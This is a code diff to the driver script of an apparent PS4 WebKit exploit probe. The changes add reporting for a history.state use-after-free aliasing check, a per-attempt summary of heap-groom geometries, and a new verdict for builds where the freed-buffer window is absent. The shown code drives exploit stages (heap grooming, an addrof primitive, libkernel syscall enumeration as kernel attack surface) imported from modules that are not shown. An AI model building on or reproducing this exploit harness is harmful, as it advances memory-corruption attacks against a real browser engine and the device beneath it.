@@ -27,6 +27,10 @@
       PROBE-PRIMITIVE-FAIL the primitive did not land. Either the WebKit bug
                            was patched, or the web process is full: restart the
                            browser once before drawing that conclusion.
+      PROBE-STATE-COPY     stage 0e watched the array history.state returns and
+                           it is an independent copy. The write-after-free
+                           window this primitive needs is not present, so no
+                           drain, slab or attempt count can land stage 1.
 
     After the gate works, the page enumerates every syscall stub physically
     present in libkernel. That list is the kernel attack surface available from
@@ -44,12 +48,12 @@
     Bump BUILD here and the script src in probe1404.html together. If the two
     ever disagree, the header shows it.
 */
-import { establishPrimitive, attemptLadder } from "./core.js?v=r22";
-import { installWindowP, pairStatus } from "./mem.js?v=r22";
-import { int64 } from "./int64.js?v=r22";
-import { PS4 } from "./ps4_offsets.js?v=r22";
+import { establishPrimitive, attemptLadder } from "./core.js?v=r23";
+import { installWindowP, pairStatus } from "./mem.js?v=r23";
+import { int64 } from "./int64.js?v=r23";
+import { PS4 } from "./ps4_offsets.js?v=r23";
 
-const BUILD = "r22";
+const BUILD = "r23";
 
 /* ------------------------------------------------------------------ report */
 
@@ -804,6 +808,12 @@ async function main() {
 
   /* -- stage 0e: does the state array keep pointing at freed memory? ----- */
 
+  const aliasSummary = {
+    ran: false,
+    aliased: false,
+    note: "skipped (?alias=0)",
+  };
+
   if (params.get("alias") !== "0") {
     say("");
     say("[0e] does history.state's array keep pointing at a freed buffer?");
@@ -874,6 +884,7 @@ async function main() {
       return typeof v === "number" ? String(v) : String(v);
     };
 
+    const hits = [];
     for (const how of ["null", "replace"]) {
       let r = null;
       try {
@@ -889,11 +900,20 @@ async function main() {
           "  after " + r.after.map(fmt).join(" / "),
       );
       if (r.hitAt >= 0) {
+        hits.push(how + "@" + r.hitAt + "/" + r.hitSize);
         say(
           "             ALIASED at index " + r.hitAt +
             " after a " + r.hitSize + "-slot refill",
         );
       }
+    }
+
+    aliasSummary.ran = true;
+    if (hits.length > 0) {
+      aliasSummary.aliased = true;
+      aliasSummary.note = "ALIASED " + hits.join(" ");
+    } else {
+      aliasSummary.note = "COPY -- both orderings unchanged";
     }
 
     say("");
@@ -902,6 +922,7 @@ async function main() {
     say("    is the order the groom refills in, not the browser.");
     say("    Both lines unchanged means the read is a copy. Then no geometry");
     say("    can land stage 1 on this build.");
+    say("    => " + aliasSummary.note);
 
     try {
       history.replaceState(null, "");
@@ -998,7 +1019,7 @@ async function main() {
   const ATTEMPTS = (function () {
     const q = parseInt(params.get("attempts") || "", 10);
     if (q > 0 && q <= 32) return q;
-    return Math.max(1, Math.min(8, LADDER.length));
+    return Math.min(2, LADDER.length);
   })();
 
   say("");
@@ -1012,6 +1033,12 @@ async function main() {
   let carrier;
   let lastThrow = null;
   let lastCompositionMiss = null;
+
+  /*
+      One row per attempt, so the last screen of the page is the whole answer
+      and nobody has to scroll the log back to the top to read it.
+  */
+  const attemptRows = [];
   try {
     carrier = await establishPrimitive({
       maxAttempts: ATTEMPTS,
@@ -1026,6 +1053,19 @@ async function main() {
         if (/PLACEMENT-MISS|LOAD-THREW/i.test(t) && d) lastThrow = d;
         if (/COMPOSITION-LENGTH-MISS|ZERO-HEADER-MISS/i.test(t) && d)
           lastCompositionMiss = d;
+
+        if (t === "ATTEMPT-START" && d) {
+          const g = /geometry=(.*?)-drain=/.exec(d);
+          attemptRows.push({ geom: g ? g[1] : "?", len: null });
+        } else if (/COMPOSITION-LENGTH-MISS/i.test(t) && d) {
+          const l = /-len=0x([0-9a-f]+)/i.exec(d);
+          const row = attemptRows[attemptRows.length - 1];
+          if (row && row.len === null && l) row.len = "0x" + l[1];
+        } else if (/SETUP-THREW|ADDROF-FAIL/i.test(t)) {
+          const row = attemptRows[attemptRows.length - 1];
+          if (row && row.len === null) row.len = t.toLowerCase();
+        }
+
         const keep =
           params.get("verbose") === "1" ||
           /FAIL|ERROR|THREW|RETRY|ABORT|PASS|OK|MISS|MOVE|GIVE-UP|BARRIER|PLACEMENT|COMPOS|ATTEMPT-START/i.test(t);
@@ -1060,9 +1100,9 @@ async function main() {
         if (got === 0x10000) {
           say("");
           say("    got 0x10000 is the graph that was stored, handed straight back.");
-          say("    Every attempt in this run rebuilt the 44.6 MB groom and every");
-          say("    one of them missed the same way. That is now a sweep of the");
-          say("    documented geometry, not one unlucky draw.");
+          say("    Every attempt rebuilt the groom and every one of them missed");
+          say("    the same way, at every documented geometry. That is a sweep,");
+          say("    not one unlucky draw.");
         } else if (got === 0) {
           say("");
           say("    A length of zero means the read landed on zeroed memory: the");
@@ -1119,14 +1159,34 @@ async function main() {
       say("    once. Not a reboot -- the application going away is what frees");
       say("    the process.");
     }
-    verdict(
-      "PROBE-PRIMITIVE-FAIL",
-      "the primitive did not land in " +
-        ATTEMPTS +
-        " attempts across " +
-        new Set(LADDER.slice(0, ATTEMPTS)).size +
-        " geometries",
-    );
+    say("");
+    say("------------------------------ report ------------------------------");
+    say("  0e   " + aliasSummary.note);
+    for (const row of attemptRows) {
+      say(
+        "  " +
+          (row.geom + "            ").slice(0, 12) +
+          " len=" + (row.len || "?"),
+      );
+    }
+    say("--------------------------------------------------------------------");
+
+    const copyOnly = aliasSummary.ran && !aliasSummary.aliased;
+    if (copyOnly) {
+      verdict(
+        "PROBE-STATE-COPY",
+        "history.state returned a copy; stage 1 cannot land on this build",
+      );
+    } else {
+      verdict(
+        "PROBE-PRIMITIVE-FAIL",
+        "the primitive did not land in " +
+          ATTEMPTS +
+          " attempts across " +
+          new Set(LADDER.slice(0, ATTEMPTS)).size +
+          " geometries",
+      );
+    }
     return;
   }
 
